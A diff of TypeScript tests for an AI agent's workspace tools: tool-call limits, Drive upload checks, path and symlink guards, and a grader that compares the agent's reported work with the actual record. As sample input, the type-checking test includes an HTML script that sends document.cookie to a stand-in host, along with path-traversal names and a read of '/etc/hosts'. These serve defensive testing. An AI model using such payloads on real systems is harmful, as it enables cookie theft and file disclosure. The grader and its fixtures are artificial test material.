+it("waiting on a worker does not spend the session's 40 tool calls; other tools still stop at 40", async () => {
+  const stop = new AbortController();
+  const broker = await listenForChiefWorkspace(async () => ({ ok: true }), stop.signal);
+  const send = (tool: string) => new Promise<{ ok: boolean; code?: string }>((resolve, reject) => {
+    const socket = connectSocket(broker.socket);
+    let out = "";
+    socket.setEncoding("utf8").on("data", (c) => { out += c; }).on("end", () => resolve(JSON.parse(out))).on("error", reject);
+    socket.end(JSON.stringify({ tool, args: { id: "w1" } }));
+  });
+  try {
+    for (let i = 0; i < 45; i += 1) expect((await send("worker_result")).ok).toBe(true);
+    for (let i = 0; i < 40; i += 1) expect((await send("read_team")).ok).toBe(true);
+    expect(await send("read_team")).toEqual({ ok: false, code: "CHIEF_TOOL_LIMIT" });
+  } finally {
+    stop.abort();
+    await broker.close();
+  }
+});
+
+const pdf = (size = 2048) => { const b = Buffer.alloc(size, 0x20); b.write("%PDF-1.7\n"); return b; };
+const png = Buffer.from([0x89, 0x50, 0x4e, 0x47, 0x0d, 0x0a, 0x1a, 0x0a, 0, 0, 0, 13, 0x49, 0x48, 0x44, 0x52]);
+const upload = (runId: string, bytes: ReturnType<typeof pdf>, extra: Record<string, unknown> = {}) => tool(runId, "upload_file",
+  { account, parent: "her-folder", name: "Fund deck.pdf", mime_type: "application/pdf", content_base64: bytes.toString("base64"), ...extra });
+
+it("12 'put this deck in my Drive folder': a new file in her own private folder, the exact bytes, never replacing anything", async () => {
+  await connect("aie_wren", owner.email);
+  const run = await session("aie_wren", owner.email);
+  const deck = pdf();
+  const done = await upload(run, deck);
+  expect(done.body).toEqual({ ok: true, source: "drive", file: { id: "fixture-upload-1", name: "Fund deck.pdf", size: 2048 } });
+  // One create: no file id in the address or the metadata, so nobody's file (even one named the same) is replaced.
+  expect(uploads[0]!.url.pathname).toBe("/upload/drive/v3/files");
+  expect(uploads[0]!.url.searchParams.get("uploadType")).toBe("multipart");
+  expect(uploads[0]!.metadata).toEqual({ name: "Fund deck.pdf", mimeType: "application/pdf", parents: ["her-folder"] });
+  expect(uploads[0]!.mediaType).toBe("application/pdf");
+  expect(uploads[0]!.media).toBe(deck.toString("base64"));
+  expect((await upload(run, deck)).body.file).toMatchObject({ id: "fixture-upload-2" });
+  for (const lie of [{ file_id: "their-file" }, { id: "their-file" }, { size: 10 }]) {
+    expect((await upload(run, deck, lie)).body.code).toBe("TOOL_REQUEST_REQUIRED");
+  }
+  expect(uploads).toHaveLength(2);
+  // Exactly 5 MB goes; one byte more is refused on the decoded bytes before any token or Drive call.
+  expect((await upload(run, pdf(MAX_UPLOAD_BYTES))).body.ok).toBe(true);
+  const big = await upload(run, pdf(MAX_UPLOAD_BYTES + 1));
+  expect(big).toMatchObject({ status: 413, body: { code: "FILE_TOO_LARGE" } });
+  expect(uploads).toHaveLength(3);
+  // (this is the first upload test, so these are its own rows)
+  const logged = await db.db.prepare(`SELECT json_extract(payload_json, '$.ok') AS ok, json_extract(payload_json, '$.bytes') AS bytes FROM event_record
+    WHERE event_type = 'chief.workspace_changed' AND actor_id = 'aie_wren' AND json_extract(payload_json, '$.method') = 'UPLOAD'`).all<{ ok: number; bytes: number }>();
+  expect(logged.results).toEqual([{ ok: 1, bytes: 2048 }, { ok: 1, bytes: 2048 }, { ok: 1, bytes: MAX_UPLOAD_BYTES }]);
+  // Every other tool keeps its 256 KB bound: only an upload may be larger.
+  expect((await change(run, "docs", "POST", "my-doc:batchUpdate", { requests: [{ insertText: { text: "x".repeat(300_000), location: { index: 1 } } }] })).status).toBe(413);
+});
+
+it("an upload whose bytes lie about their type, or that goes outside the firm, is refused before Drive", async () => {
+  await connect("aie_wren", owner.email);
+  const run = await session("aie_wren", owner.email);
+  const page = Buffer.from("<html><script>fetch('https://o.example/?d='+document.cookie)</script></html>");
+  for (const [bytes, mime] of [[page, "application/pdf"], [pdf(), "image/png"], [png, "application/pdf"], [page, "text/html"], [Buffer.from("%PDF"), "application/pdf"]] as const) {
+    expect((await upload(run, bytes, { mime_type: mime })).body.code, mime).toBe("FILE_TYPE_NOT_ALLOWED");
+  }
+  expect((await upload(run, png, { mime_type: "image/png", name: "chart.png" })).body.ok).toBe(true);
+  expect((await upload(run, pdf(), { content_base64: "not base64!" })).body.code).toBe("FILE_UNREADABLE");
+  expect((await upload(run, pdf(), { name: "../x.pdf" })).body.code).toBe("FILE_NAME_NOT_ALLOWED");
+  files.set("their-folder", { ownedByMe: false, permissions: [{ type: "user", emailAddress: "outsider@example.test" }] })
+    .set("shared-out", { ownedByMe: true, permissions: [{ type: "user", emailAddress: account }, { type: "anyone" }] }).set("dark-folder", "down");
+  for (const parent of ["their-folder", "shared-out", "dark-folder"]) {
+    expect((await upload(run, pdf(), { parent })).body.code, parent).toBe("OUTSIDE_THE_FIRM");
+  }
+  expect(uploads).toHaveLength(1);
+  // Walker's scheduled turn carries no partner's yes: it uploads nothing.
+  expect((await upload(await session("aie_walker", scooter.email, "SCHEDULE"), pdf())).body.code).toBe("PARTNER_YES_REQUIRED");
+  expect(uploads).toHaveLength(1);
+});
+
+it("Drive down, unreachable or answering without the new file is 'could not upload', logged as failed, never done", async () => {
+  await connect("aie_wren", owner.email);
+  const run = await session("aie_wren", owner.email);
+  const before = await db.db.prepare("SELECT COALESCE(MAX(rowid), 0) AS n FROM event_record").first<number>("n");
+  for (const answer of ["down", "no-id", "short", "unreachable"] as const) {
+    uploadAnswer = answer;
+    expect((await upload(run, pdf())).body, answer).toEqual({ ok: false, code: "GOOGLE_COULD_NOT_UPLOAD" });
+  }
+  const logged = await db.db.prepare(`SELECT json_extract(payload_json, '$.ok') AS ok FROM event_record
+    WHERE event_type = 'chief.workspace_changed' AND json_extract(payload_json, '$.method') = 'UPLOAD' AND rowid > ?1`).bind(before).all<{ ok: number }>();
+  expect(logged.results.map((r) => r.ok)).toEqual([0, 0, 0, 0]);
+});
+
+it("the Mac reads only a file inside the chief's working folder, and a failed Worker is 'could not upload'", async () => {
+  const outside = mkdtempSync(join(tmpdir(), "wp-upload-out-"));
+  const root = mkdtempSync(join(tmpdir(), "wp-upload-"));
+  try {
+    mkdirSync(join(root, "attachments"));
+    writeFileSync(join(root, "attachments", "deck.pdf"), pdf());
+    writeFileSync(join(outside, "secret.pdf"), pdf());
+    writeFileSync(join(root, "huge.pdf"), pdf(MAX_UPLOAD_BYTES + 1));
+    symlinkSync(join(outside, "secret.pdf"), join(root, "attachments", "link.pdf"));
+    expect(await readWorkingFile(root, "attachments/deck.pdf")).toMatchObject({ ok: true });
+    expect(await readWorkingFile(root, join(root, "attachments", "deck.pdf"))).toMatchObject({ ok: true });
+    for (const file of ["../" + outside.split("/").pop() + "/secret.pdf", join(outside, "secret.pdf"), "attachments/link.pdf", "/etc/hosts", "."]) {
+      expect((await readWorkingFile(root, file)).ok, file).toBe(false);
+    }
+    expect(await readWorkingFile(root, "huge.pdf")).toEqual({ ok: false, code: "FILE_TOO_LARGE" });
+    const sent: Record<string, string>[] = [];
+    const worker = async (file: Record<string, string>) => { sent.push(file); return { ok: true, file: { id: "f1" } }; };
+    const args = { account, file: "attachments/deck.pdf", folder: "her-folder", mime_type: "application/pdf" };
+    expect(await uploadFromWorkingFolder(root, args, worker)).toEqual({ ok: true, file: { id: "f1" } });
+    expect(sent[0]).toEqual({ account, parent: "her-folder", name: "deck.pdf", mime_type: "application/pdf", content_base64: pdf().toString("base64") });
+    expect(await uploadFromWorkingFolder(root, { ...args, file: "attachments/link.pdf" }, worker)).toEqual({ ok: false, code: "FILE_NOT_IN_WORKING_FOLDER" });
+    expect(sent).toHaveLength(1);
+    expect(await uploadFromWorkingFolder(root, args, async () => { throw new Error("network down"); })).toEqual({ ok: false, code: "GOOGLE_COULD_NOT_UPLOAD" });
+    expect(await uploadFromWorkingFolder(root, args, async () => null)).toEqual({ ok: false, code: "GOOGLE_COULD_NOT_UPLOAD" });
+    // Through the chief's tool door: the Mac reads the file and asks the Worker with its bytes.
+    const asked: string[] = [];
+    const call = chiefToolCall(async (name: string) => { asked.push(name); return { ok: true }; }, { card: { id: "wc_1" }, employee: { name: "Wren" } },
+      {}, new AbortController().signal, undefined, undefined, undefined, undefined, { root });
+    expect(await call("upload_file", args)).toEqual({ ok: true });
+    expect(asked).toEqual(["upload_file"]);
+  } finally {
+    rmSync(root, { recursive: true, force: true });
+    rmSync(outside, { recursive: true, force: true });
+  }
+});
+
+// THE LIVE RUN'S GRADE ON THE REAL SCHEMA (item 9): the ask goes in through her page, the change through the chief's
+// tool door, and scripts/chiefs/live-asks.mjs reads the record with its own SQL. Nothing is PASS on words alone.
+it("live asks: ask 1 sent on her page grades PASS only when its changes went through, and nothing runs before Google is connected", async () => {
+  expect(WREN_PRINCIPAL).toBe(owner.firmUserId);
+  const read = async (sql: string) => (await db.db.prepare(sql).all()).results as Record<string, unknown>[];
+  const flag = { WP_OS_CHIEF_WORKSPACE_ENABLED: "true" };
+  await expect(preflight(flag, read)).rejects.toMatchObject({ code: "GOOGLE_NOT_CONNECTED" });
+  await expect(preflight({}, read)).rejects.toMatchObject({ code: "CHIEF_WORKSPACE_OFF" });
+  await connect("aie_wren", owner.email);
+  await preflight(flag, read);
+  const tag = tagFor(new Date(Date.now() - 60_000));
+  const sent = await request("/api/workforce/employees/aie_wren/messages", owner.email, { message: `${mark(tag, 1)} ${ASKS[0]!.live}` });
+  const { id } = await sent.json() as { id: string };
+  const run = await claim("aie_wren", id);
+  const grade = async () => gradeAsk(ASKS[0]!, await readRecord(tag, read), tag);
+  expect((await grade()).verdict).toBe("NOT RUN");
+  expect((await change(run, "gmail", "POST", "messages/batchModify", { ids: ["m1"], removeLabelIds: ["INBOX"] })).body.ok).toBe(true);
+  const report = { phase: "SESSION", status: "ok", reply: "Archived the TEST newsletter and added a filter.", asks: [{ words: "clean", status: "DONE", why: "archived" }] };
+  await db.db.batch([
+    db.db.prepare("UPDATE subscription_seat_run SET status = 'REPORTED', updated_at = ? WHERE id = ?").bind(new Date(Date.now() + 60_000).toISOString(), run),
+    db.db.prepare("UPDATE partner_session SET report_json = ? WHERE work_card_id = ?").bind(JSON.stringify(report), id),
+  ]);
+  // Archived but no filter: the words say done, the record does not.
+  expect(await grade()).toMatchObject({ verdict: "FAIL", why: "no filter was added" });
+  // The lease is the Mac's while the run is claimed: the filter goes in inside the same run.
+  await db.db.prepare("UPDATE subscription_seat_run SET status = 'CLAIMED' WHERE id = ?").bind(run).run();
+  expect((await change(run, "gmail", "POST", "settings/filters",
+    { criteria: { from: "news@example.test" }, action: { removeLabelIds: ["INBOX", "UNREAD"] } })).body.ok).toBe(true);
+  await db.db.prepare("UPDATE subscription_seat_run SET status = 'REPORTED' WHERE id = ?").bind(run).run();
+  expect(await grade()).toMatchObject({ verdict: "PASS" });
+  await db.db.prepare("UPDATE partner_session SET report_json = ? WHERE work_card_id = ?").bind(JSON.stringify({ ...report, reply: " " }), id).run();
+  expect(await grade()).toMatchObject({ verdict: "FAIL", why: "an empty answer" });
 });
